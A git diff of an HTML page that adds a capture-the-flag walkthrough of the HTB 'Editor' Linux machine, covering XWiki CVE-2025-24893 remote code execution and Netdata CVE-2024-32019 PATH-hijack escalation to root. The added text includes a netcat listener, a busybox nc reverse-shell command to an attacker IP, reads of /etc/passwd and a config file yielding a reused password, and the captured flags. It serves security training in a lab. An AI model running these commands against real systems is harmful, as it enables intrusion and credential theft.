@@ -3,139 +3,491 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Support Machine Writeup - ANXS3C</title>
+  <meta name="description" content="Editor Linux Machine Writeup - XWiki CVE-2025-24893 RCE, credential extraction, and Netdata CVE-2024-32019 privilege escalation" />
+  <meta name="keywords" content="Editor, HTB, Linux, XWiki, CVE-2025-24893, Netdata, CVE-2024-32019, SUID, PATH Hijacking, Reverse Shell" />
+  <meta name="author" content="ANXS3C" />
+  <title>Editor Linux Machine Writeup - ANXS3C</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&family=JetBrains+Mono:wght@400;600;700&display=swap" rel="stylesheet" />
   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" />
-  <link rel="stylesheet" href="/css/style.css" />
-  <style>
-    .writeup-container {
-      max-width: 900px;
-      margin: 100px auto 50px;
-      padding: 0 20px;
-    }
-    .writeup-header {
-      margin-bottom: 40px;
-      border-bottom: 1px solid var(--border-color);
-      padding-bottom: 20px;
-    }
-    .writeup-header h1 {
-      font-size: 2.5rem;
-      margin-bottom: 10px;
-    }
-    .writeup-meta {
-      display: flex;
-      gap: 20px;
-      flex-wrap: wrap;
-      color: var(--text-muted);
-    }
-    .writeup-meta span {
-      background: var(--bg-card);
-      padding: 4px 12px;
-      border-radius: 20px;
-      font-size: 0.85rem;
-    }
-    .writeup-body {
-      line-height: 1.8;
-    }
-    .writeup-body h2 {
-      margin-top: 40px;
-      margin-bottom: 20px;
-      padding-bottom: 10px;
-      border-bottom: 2px solid var(--border-color);
-    }
-    .writeup-body h3 {
-      margin-top: 30px;
-      margin-bottom: 15px;
-    }
-    .writeup-body pre {
-      background: var(--bg-card);
-      padding: 20px;
-      border-radius: 8px;
-      overflow-x: auto;
-      font-family: 'JetBrains Mono', monospace;
-      font-size: 0.9rem;
-      margin: 20px 0;
-      border: 1px solid var(--border-color);
-    }
-    .writeup-body code {
-      background: var(--bg-card);
-      padding: 2px 6px;
-      border-radius: 4px;
-      font-family: 'JetBrains Mono', monospace;
-      font-size: 0.9rem;
-    }
-    .back-link {
-      display: inline-block;
-      margin-top: 40px;
-      padding: 12px 24px;
-      background: var(--primary-color);
-      color: white;
-      border-radius: 8px;
-      text-decoration: none;
-      transition: opacity 0.3s;
-    }
-    .back-link:hover {
-      opacity: 0.8;
-    }
-  </style>
+  <link rel="stylesheet" href="../../../css/style.css" />
+  <link rel="stylesheet" href="../../../css/writeup.css" />
+  <script src="../../../js/writeup-enhancements.js" defer></script>
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>" />
 </head>
-<body>
+<body class="writeup-page">
+  <a href="#main" class="skip-link">Skip to content</a>
+
+  <div class="cursor-dot" id="cursorDot"></div>
+  <div class="cursor-ring" id="cursorRing"></div>
+
+  <div class="writeup-progress" role="progressbar" aria-label="Reading progress">
+    <div class="progress-bar" id="writeupProgress"></div>
+  </div>
+
   <nav class="navbar" id="navbar">
     <div class="container">
-      <a href="/" class="logo"><span>🛡️ </span>ANXS<span>3C</span></a>
-      <ul class="nav-links">
-        <li><a href="/#expertise">Expertise</a></li>
-        <li><a href="/#portfolio">Projects</a></li>
-        <li><a href="/#writeups">Writeups</a></li>
-        <li><a href="/#contact">Contact</a></li>
+      <a href="../../../" class="logo"><span>🛡️ </span>ANXS<span>3C</span></a>
+      <ul class="nav-links" id="navLinks">
+        <li><a href="https://anxs3c.github.io/#writeups">Writeups</a></li>
       </ul>
+      <div class="nav-controls">
+        <button class="theme-toggle" id="themeToggle" aria-label="Toggle theme">
+          <i class="fas fa-moon"></i>
+        </button>
+        <button class="hamburger" id="hamburger" aria-label="Toggle menu">
+          <span></span><span></span><span></span>
+        </button>
+      </div>
     </div>
   </nav>
 
-  <main>
+  <div class="cyber-lines" aria-hidden="true">
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line-vertical"></div>
+    <div class="line-vertical"></div>
+    <div class="line-vertical"></div>
+  </div>
+
+  <main id="main">
     <div class="writeup-container">
-      <div class="writeup-header">
-        <h1>Support Machine Writeup</h1>
+      <header class="writeup-header">
+        <div class="badge">Writeup</div>
+        <h1>Editor <span class="highlight">Linux Machine</span></h1>
+        <p class="subtitle">
+          XWiki CVE-2025-24893 remote code execution, credential extraction from configuration files,
+          and Netdata CVE-2024-32019 SUID privilege escalation to root
+        </p>
         <div class="writeup-meta">
-          <span><i class="fas fa-tag"></i> Active Directory</span>
-          <span><i class="fas fa-signal"></i> Medium</span>
-          <span><i class="fas fa-calendar"></i> June 2026</span>
-          <span><i class="fas fa-server"></i> Windows</span>
+          <span class="meta-tag"><i class="fas fa-tag"></i> Linux</span>
+          <span class="meta-tag"><i class="fas fa-signal"></i> Easy</span>
+          <span class="meta-tag"><i class="fas fa-calendar"></i> May 2025</span>
+          <span class="meta-tag"><i class="fas fa-server"></i> Ubuntu</span>
+          <span class="meta-tag"><i class="fas fa-clock"></i> 1+ hours</span>
+          <span class="meta-tag"><i class="fab fa-github"></i> <a href="https://github.com/anxs3c" target="_blank" rel="noopener">GitHub</a></span>
         </div>
-      </div>
+      </header>
 
-      <div class="writeup-body">
-        <h2>Introduction</h2>
-        <p>This is a detailed walkthrough of the Support machine, covering AD enumeration, RBCD abuse, and DCSync attacks...</p>
+      <nav class="toc" aria-label="Table of Contents">
+        <div class="toc-header">
+          <i class="fas fa-list" aria-hidden="true"></i>
+          <h3>Contents</h3>
+        </div>
+        <ul class="toc-grid">
+          <li><a href="#overview">Overview</a></li>
+          <li><a href="#phase1">Phase 1 - Setup &amp; VPN</a></li>
+          <li><a href="#phase2">Phase 2 - Enumeration</a></li>
+          <li><a href="#phase3">Phase 3 - Web Recon</a></li>
+          <li><a href="#phase4">Phase 4 - Exploitation</a></li>
+          <li><a href="#phase5">Phase 5 - Finding Credentials</a></li>
+          <li><a href="#phase6">Phase 6 - User Flag</a></li>
+          <li><a href="#phase7">Phase 7 - Privilege Escalation</a></li>
+          <li><a href="#phase8">Phase 8 - Root Flag</a></li>
+          <li><a href="#readmore">Read More</a></li>
+        </ul>
+      </nav>
 
-        <h2>Reconnaissance</h2>
-        <p>First, let's perform initial enumeration...</p>
-        <pre><code>nmap -sC -sV -p- 10.10.10.10</code></pre>
+      <article class="writeup-body">
+        <h2 id="overview">Overview</h2>
+        <p><strong>Editor</strong> is an easy Linux machine that demonstrates several important penetration testing concepts:</p>
+        <ul>
+          <li><strong>Enumeration</strong></li>
+          <li><strong>Reverse Shell</strong></li>
+          <li><strong>Privilege Escalation</strong></li>
+          <li><strong>PATH Hijacking</strong></li>
+          <li><strong>Python &amp; C exploitation</strong></li>
+        </ul>
 
-        <h2>Initial Access</h2>
-        <p>We discover SMB access with anonymous credentials...</p>
-        <pre><code>smbclient -N //10.10.10.10/Share</code></pre>
+        <div class="info-box">
+          <strong>Machine Information:</strong><br />
+          <strong>Machine OS:</strong> Linux<br />
+          <strong>Machine Name:</strong> Editor<br />
+          <strong>Machine Difficulty:</strong> Easy<br />
+          <strong>Skills:</strong> Enumeration, Reverse Shell, Privilege Escalation, PATH Hijacking, python, c
+        </div>
 
-        <h2>Privilege Escalation</h2>
-        <p>Using RBCD attack to compromise the domain...</p>
-        <pre><code>python3 rbcd.py -t support.local -u user</code></pre>
+        <div class="attack-phase">
+          <h3>Attack Phases</h3>
+          <ol>
+            <li><strong>Phase 1</strong> Setup &amp; VPN</li>
+            <li><strong>Phase 2</strong> Enumeration and Reconnaissance</li>
+            <li><strong>Phase 3</strong> Web Recon &amp; Vulnerability Identification</li>
+            <li><strong>Phase 4</strong> Exploitation (Reverse Shell)</li>
+            <li><strong>Phase 5</strong> Finding User Credentials</li>
+            <li><strong>Phase 6</strong> User Flag</li>
+            <li><strong>Phase 7</strong> Privilege Escalation</li>
+            <li><strong>Phase 8</strong> Root Flag</li>
+          </ol>
+        </div>
 
-        <h2>Conclusion</h2>
-        <p>Final thoughts and lessons learned from this machine...</p>
-      </div>
+        <h2 id="phase1">Phase 1 - Setup &amp; VPN</h2>
+        <p>I connected to the HTB VPN, confirmed my network interfaces and check the connection to machine:</p>
 
-      <a href="/#writeups" class="back-link">
-        <i class="fas fa-arrow-left"></i> Back to Writeups
-      </a>
+        <pre data-lang="bash"><code>└──╼ $ sudo openvpn lab_achnr.ovpn</code></pre>
+        <pre data-lang="bash"><code>└──╼ $ ip addr</code></pre>
+        <pre data-lang="bash"><code>└──╼ $ ping -c 4 10.10.11.80</code></pre>
+
+        <h2 id="phase2">Phase 2 - Enumeration and Reconnaissance</h2>
+
+        <p><strong>- Scanning with nmap</strong></p>
+
+        <pre data-lang="bash"><code>└──╼ $ sudo nmap -sC -sV -p- -vv -oA scan1 10.10.11.80</code></pre>
+
+        <pre data-lang="text"><code>Nmap scan report for editor.htb (10.10.11.80)
+Host is up, received echo-reply ttl 63 (0.55s latency).
+Scanned at 2025-05-31 00:58:58 +01 for 22s
+Not shown: 997 closed tcp ports (reset)
+
+
+PORT     STATE SERVICE REASON         VERSION
+
+22/tcp   open  ssh     syn-ack ttl 63 OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 3e:ea:45:4b:c5:d1:6d:6f:e2:d4:d1:3b:0a:3d:a9:4f (ECDSA)
+| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBJ+m7rYl1vRtnm789pH3IRhxI4CNCANVj+N5kovboNzcw9vHsBwvPX3KYA3cxGbKiA0VqbKRpOHnpsMuHEXEVJc=
+|   256 64:cc:75:de:4a:e6:a5:b4:73:eb:3f:1b:cf:b4:e3:94 (ED25519)
+|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOtuEdoYxTohG80Bo6YCqSzUY9+qbnAFnhsk4yAZNqhM
+
+80/tcp   open  http    syn-ack ttl 63 nginx 1.18.0 (Ubuntu)
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+| http-methods: 
+|_  Supported Methods: GET HEAD
+|_http-title: Editor - SimplistCode Pro
+
+8080/tcp open  http    syn-ack ttl 63 Jetty 10.0.20
+| http-methods: 
+|   Supported Methods: OPTIONS GET HEAD PROPFIND LOCK UNLOCK
+|_  Potentially risky methods: PROPFIND LOCK UNLOCK
+|_http-open-proxy: Proxy might be redirecting requests
+| http-cookie-flags: 
+|   /: 
+|     JSESSIONID: 
+|_      httponly flag not set
+| http-title: XWiki - Main - Intro
+|_Requested resource was http://editor.htb:8080/xwiki/bin/view/Main/
+| http-webdav-scan: 
+|   WebDAV type: Unknown
+|   Server Type: Jetty(10.0.20)
+|_  Allowed Methods: OPTIONS, GET, HEAD, PROPFIND, LOCK, UNLOCK
+| http-robots.txt: 50 disallowed entries (40 shown)
+| /xwiki/bin/viewattachrev/ /xwiki/bin/viewrev/ 
+| /xwiki/bin/pdf/ /xwiki/bin/edit/ /xwiki/bin/create/ 
+| /xwiki/bin/inline/ /xwiki/bin/preview/ /xwiki/bin/save/ 
+| /xwiki/bin/saveandcontinue/ /xwiki/bin/rollback/ /xwiki/bin/deleteversions/ 
+| /xwiki/bin/cancel/ /xwiki/bin/delete/ /xwiki/bin/deletespace/ 
+| /xwiki/bin/undelete/ /xwiki/bin/reset/ /xwiki/bin/register/ 
+| /xwiki/bin/propupdate/ /xwiki/bin/propadd/ /xwiki/bin/propdisable/ 
+| /xwiki/bin/propenable/ /xwiki/bin/propdelete/ /xwiki/bin/objectadd/ 
+| /xwiki/bin/commentadd/ /xwiki/bin/commentsave/ /xwiki/bin/objectsync/ 
+| /xwiki/bin/objectremove/ /xwiki/bin/attach/ /xwiki/bin/upload/ 
+| /xwiki/bin/temp/ /xwiki/bin/downloadrev/ /xwiki/bin/dot/ 
+| /xwiki/bin/delattachment/ /xwiki/bin/skin/ /xwiki/bin/jsx/ /xwiki/bin/ssx/ 
+| /xwiki/bin/login/ /xwiki/bin/loginsubmit/ /xwiki/bin/loginerror/ 
+|_/xwiki/bin/logout/
+|_http-server-header: Jetty(10.0.20)
+
+
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done at Sat May 31 00:59:20 2025 -- 1 IP address (1 host up) scanned in 22.51 seconds</code></pre>
+
+        <pre data-lang="text"><code>-sC : run the default NSE scripts, equivalent to --script=default
+
+-sV : detect service versions
+
+-p- : scan all TCP ports (1–65535)
+
+-vv : more detailed output
+
+-oA : save results in all formats (.nmap, .gnmap, .xml)</code></pre>
+
+        <p>Key results:</p>
+        <ul>
+          <li><code>22/tcp</code> — OpenSSH 8.9p1 (Ubuntu)</li>
+          <li><code>80/tcp</code> — nginx 1.18.0 (redirects to <code>editor.htb</code>)</li>
+          <li><code>8080/tcp</code> — Jetty 10.0.20 serving <strong>XWiki</strong> (WebDAV methods allowed: PROPFIND, LOCK, UNLOCK)</li>
+          <li><code>robots.txt</code> on XWiki included many admin endpoints which were useful for focused testing.</li>
+        </ul>
+
+        <p>I added the target <code>http://editor.htb</code> to <code>/etc/hosts</code> so the virtual hostname resolved correctly in my browser:</p>
+
+        <pre data-lang="bash"><code>└──╼ $ sudo vim /etc/hosts</code></pre>
+
+        <p>or by smart method :</p>
+
+        <pre data-lang="bash"><code>└──╼ $ echo "10.10.11.80 editor.htb" | sudo tee -a /etc/hosts</code></pre>
+
+        <h2 id="phase3">Phase 3 - Web Recon &amp; Vulnerability Identification</h2>
+
+        <p><strong>- Vulnerability Identification</strong></p>
+        <ul>
+          <li>When I visited <code>http://editor.htb:8080/xwiki/bin/view/Main/</code>, I checked the footer and found the XWiki version: <strong>XWiki Debian 15.10.8</strong></li>
+          <li>I found that this XWiki version was vulnerable to CVE-2025-24893</li>
+          <li>This vulnerability allows remote code execution (RCE) with authenticated access</li>
+        </ul>
+
+        <div class="warning-box">
+          <strong>CVE-2025-24893:</strong> Unauthenticated Remote Code Execution in XWiki
+        </div>
+
+        <blockquote>
+          scroll down to <code>READ MORE</code> part and read about CVE-2025-24893
+        </blockquote>
+
+        <h2 id="phase4">Phase 4 - Exploitation (Reverse Shell)</h2>
+
+        <h3>Set up listener</h3>
+
+        <pre data-lang="bash"><code>└──╼ $ nc -lvnp 1337</code></pre>
+
+        <pre data-lang="text"><code>nc : netcat program (network utility for reading/writing TCP/UDP connections).
+
+-l : listen mode: act as a server and wait for incoming connections.
+
+-v : verbose: print extra information about connections (who connected, IP/port, etc.).
+
+-n : numeric: do not perform DNS lookups; use numeric IPs only (faster / avoids delays).
+
+-p : port: specify the local port to bind to (required by some nc implementations).
+
+1337 : the TCP port number to listen on</code></pre>
+
+        <h3>Execute reverse shell</h3>
+
+        <pre data-lang="bash"><code>└──╼ $ python3 CVE-2025-24893.py -t 'http://10.10.1180:8080' -c 'busybox nc 10.xx.16.17 1337 -e /bin/bash'</code></pre>
+
+        <pre data-lang="text"><code>python3 : run the program using python
+
+CVE-2025-24893.py : the Python PoC script
+
+-t : option flag refers to “URL” (the script expects the target base URL with this flag)
+
+http://10.10.11.80:8080 : the target address: http scheme, IP 10.10.11.80, port 8080 (where the vulnerable app listens)
+
+-c : option flag meaning “command” (the script will attempt to run the following command on the target)
+
+busybox : the Busybox binary on the target (a single executable that provides many small Unix tools)
+
+nc : netcat (network utility provided by BusyBox in this case) — used to open TCP/UDP connections
+
+10.xx.16.17 : attacker machine IP (the address the target should connect back to)
+
+1337 : TCP port on the attacker machine that will receive the incoming connection
+
+-e : netcat option that executes the specified program and attaches its stdio to the network socket
+
+/bin/bash : the shell to execute on the target, provides an interactive shell to the listener</code></pre>
+
+        <div class="success-box">
+          <strong>The connection succeeded, and I obtained a shell as the xwiki user</strong>
+        </div>
+
+        <h2 id="phase5">Phase 5 - Finding User Credentials</h2>
+
+        <pre data-lang="bash"><code>python3 -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
+
+        <p>I imported the pty module and ran <code>pty.spawn("/bin/bash")</code> to make the shell interactive, so command entry and tab completion worked as expected.</p>
+
+        <pre data-lang="bash"><code>xwiki@editor:/home$ whoami      
+xwiki</code></pre>
+
+        <pre data-lang="bash"><code>xwiki@editor:/home$ ls
+oliver</code></pre>
+
+        <pre data-lang="bash"><code>xwiki@editor:/home$ cd oliver
+cd oliver
+bash: cd: oliver: Permission denied</code></pre>
+
+        <p>Access to the user home <code>/home/oliver</code> was denied, so I examined Xwiki's configuration files for possible passwords</p>
+
+        <pre data-lang="bash"><code>xwiki@editor:/etc$ cat passwd</code></pre>
+
+        <p>I searched for XWiki configuration files (hibernate.cfg.xml, xwiki.cfg, xwiki.properties) and found that <code>hibernate.cfg.xml</code> contained the database password</p>
+
+        <pre data-lang="bash"><code>xwiki@editor:/$ find /* -type f -name "*.cfg.xml" 2>/dev/null
+
+/etc/xwiki/hibernate.cfg.xml
+/usr/share/xwiki/templates/mysql/hibernate.cfg.xml
+/var/lib/ucf/cache/:etc:xwiki:hibernate.cfg.xml</code></pre>
+
+        <p><code>/etc/xwiki/hibernate.cfg.xml</code></p>
+
+        <pre data-lang="bash"><code>xwiki@editor:/$ cat /etc/xwiki/hibernate.cfg.xml | grep -i "pass"
+
+&lt;$ cat /etc/xwiki/hibernate.cfg.xml | grep -i "pass"
+    &lt;property name="hibernate.connection.password"&gt;theEd1t0rTeam99&lt;/property&gt;
+    &lt;property name="hibernate.connection.password"&gt;xwiki&lt;/property&gt;
+    &lt;property name="hibernate.connection.password"&gt;xwiki&lt;/property&gt;
+    &lt;property name="hibernate.connection.password"&gt;&lt;/property&gt;
+    &lt;property name="hibernate.connection.password"&gt;xwiki&lt;/property&gt;
+    &lt;property name="hibernate.connection.password"&gt;xwiki&lt;/property&gt;
+    &lt;property name="hibernate.connection.password"&gt;&lt;/property&gt;</code></pre>
+
+        <div class="highlight-box">
+          <strong>PASSWORD FOUND:</strong> <code>theEd1t0rTeam99</code><br />
+          This password could be used to ssh log in as the <code>oliver</code> user
+        </div>
+
+        <h2 id="phase6">Phase 6 - Accessing User Flag</h2>
+
+        <p>Using the credentials from the XWiki configuration, I access into the machine as oliver:</p>
+
+        <pre data-lang="bash"><code>└──╼ $ ssh oliver@editor.htb</code></pre>
+
+        <p>After success logging in, I navigated to the home directory and checked the files:</p>
+
+        <pre data-lang="bash"><code>oliver@editor:~$ ls
+Buttons  linpeas.sh  nvme  user.txt</code></pre>
+
+        <pre data-lang="bash"><code>oliver@editor:~$ cat user.txt 
+66630784f13ee52b0392001e8fd88337</code></pre>
+
+        <div class="success-box">
+          <strong>I FOUND THE USER FLAG</strong>
+        </div>
+
+        <h2 id="phase7">Phase 7 - Privilege Escalation</h2>
+
+        <pre data-lang="bash"><code>oliver@editor:/$ cd /root/
+-bash: cd: /root/: Permission denied</code></pre>
+
+        <p>I searched for SUID binaries:</p>
+
+        <pre data-lang="bash"><code>oliver@editor:~$ find / -perm -4000 -type f 2&gt; /dev/null
+
+/opt/netdata/usr/libexec/netdata/plugins.d/cgroup-network
+/opt/netdata/usr/libexec/netdata/plugins.d/network-viewer.plugin
+/opt/netdata/usr/libexec/netdata/plugins.d/local-listeners
+/opt/netdata/usr/libexec/netdata/plugins.d/ndsudo
+/opt/netdata/usr/libexec/netdata/plugins.d/ioping
+/opt/netdata/usr/libexec/netdata/plugins.d/nfacct.plugin
+/opt/netdata/usr/libexec/netdata/plugins.d/ebpf.plugin
+/usr/bin/newgrp
+/usr/bin/gpasswd
+/usr/bin/su
+/usr/bin/umount
+/usr/bin/chsh
+/usr/bin/fusermount3
+/usr/bin/sudo
+/usr/bin/passwd
+/usr/bin/mount
+/usr/bin/chfn
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/openssh/ssh-keysign
+/usr/libexec/polkit-agent-helper-1</code></pre>
+
+        <pre data-lang="text"><code>find : the command to search for files and directories
+
+/ : the starting path for the search (root of the filesystem)
+
+-perm : option to match file permissions
+
+-4000 : permission mask to match SUID files (the leading 4 = SUID bit)
+
+-type : option to match entry type
+
+f : argument to -type, means “regular file”
+
+2&gt; : shell redirection for stderr (file descriptor 2)</code></pre>
+
+        <p>I noticed binaries <code>/opt/netdata/usr/libexec/netdata/plugins.d/*</code></p>
+
+        <p>These <code>Netdata</code> plugin binaries caught my attention because they were <code>SUID</code> and potentially vulnerable, netdata is often run as <code>root</code> or with elevated privileges, and improperly secured or outdated plugins can sometimes allow privilege escalation.</p>
+
+        <p>The scan revealed a netdata plugin at <code>/opt/netdata/usr/libexec/netdata/plugins.d/ndsudo</code>, which was vulnerable to <code>CVE‑2024‑32019</code> and allowed arbitrary code execution as root</p>
+
+        <p>I wrote a C program to exploit CVE‑2024‑32019 and gain root privileges</p>
+
+        <pre data-lang="bash"><code>gcc -Wall -Werror -Wextra CVE-2024-32019.c -o nvme &amp;&amp; chmod +x nvme</code></pre>
+
+        <pre data-lang="bash"><code>└──╼ $ scp nvme oliver@editor.htb:/tmp
+
+oliver@editor.htb's password:
+nvme                                                                             100%   16KB  25.3KB/s   00:00    </code></pre>
+
+        <p>I compiled the program and transfered binary program to the target machine</p>
+
+        <pre data-lang="bash"><code>oliver@editor:/tmp$ export PATH+=:/tmp</code></pre>
+
+        <p>I added <code>/tmp</code> to my PATH, which meant any program I launched would look in <code>/tmp</code> for executables, but only after checking the directories already listed</p>
+
+        <pre data-lang="bash"><code>oliver@editor:/tmp$ /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo nvme-list</code></pre>
+
+        <p>I ran the netdata helper <code>ndsudo</code> and passed it the <code>nvme-list</code> argument</p>
+
+        <h2 id="phase8">Phase 8 - Accessing Root Flag</h2>
+
+        <pre data-lang="bash"><code>root@editor:/root ls /root/
+root.txt  scripts  snap</code></pre>
+
+        <pre data-lang="bash"><code>root@editor:/root cat root.txt 
+dc1ead0e404ffa911fca9800fe095f25</code></pre>
+
+        <div class="success-box">
+          <strong>I FOUND THE ROOT FLAG</strong>
+        </div>
+
+        <h2 id="readmore">READ MORE (search by yourself)</h2>
+
+        <ul>
+          <li>Vulnerability - CVE-2025-24893 (XWiki RCE)</li>
+          <li>SUID Binaries - CVE-2024-32019 (Netdata ndsudo / PATH hijack)</li>
+          <li>RCE - Remote Code Execution and Reverse Shell</li>
+          <li>Privilege Escalation - PATH Hijacking</li>
+          <li>Linux SUID Binaries and Exploitation Techniques</li>
+          <li>Netdata Security Vulnerabilities</li>
+        </ul>
+
+        <br><br>
+        <div class="warning-box">
+          <strong>Disclaimer &amp; Terms of Use</strong><br />
+          This writeup is published strictly for <strong>educational purposes, authorized security research, and defensive awareness</strong>. All techniques, commands, and exploitation steps documented herein were performed exclusively within a controlled, authorized virtual lab environment.<br /><br />
+          <strong>Do not</strong> attempt to apply these methods against any system, network, or infrastructure without explicit, prior written authorization from the system owner. Unauthorized access to computer systems is illegal. The author (<strong>ANXS3C</strong>) assumes no responsibility or liability for any misuse, damage, or legal consequences resulting from the information provided in this writeup.
+        </div>
+      </article>
+
+      <footer class="writeup-footer">
+        <a href="../../../#writeups" class="back-link">
+          <i class="fas fa-arrow-left" aria-hidden="true"></i> Back to Writeups
+        </a>
+        <div class="share-links">
+          <a href="https://www.linkedin.com/in/achrafnouri/" aria-label="Share on LinkedIn" title="Share on LinkedIn">
+            <i class="fab fa-linkedin-in" aria-hidden="true"></i>
+          </a>
+          <a href="https://github.com/anxs3c" target="_blank" rel="noopener" aria-label="View on GitHub" title="View on GitHub">
+            <i class="fab fa-github" aria-hidden="true"></i>
+          </a>
+        </div>
+      </footer>
     </div>
   </main>
 
   <footer class="footer">
     <div class="container">
+      <div class="footer-grid">
+        <div>
+          <a href="../../../" class="footer-logo">ANXS<span>3C</span></a>
+          <p>Red Team Operator · Offensive Security</p>
+        </div>
+      </div>
       <div class="footer-bottom">
         <span>&copy; 2026 ANXS3C · All rights reserved</span>
       </div>
     </div>
   </footer>
+
+  <button class="back-to-top" id="backToTop" aria-label="Back to top">
+    <i class="fas fa-arrow-up" aria-hidden="true"></i>
+  </button>
+
+  <script src="../../../js/main.js"></script>
 </body>
 </html>
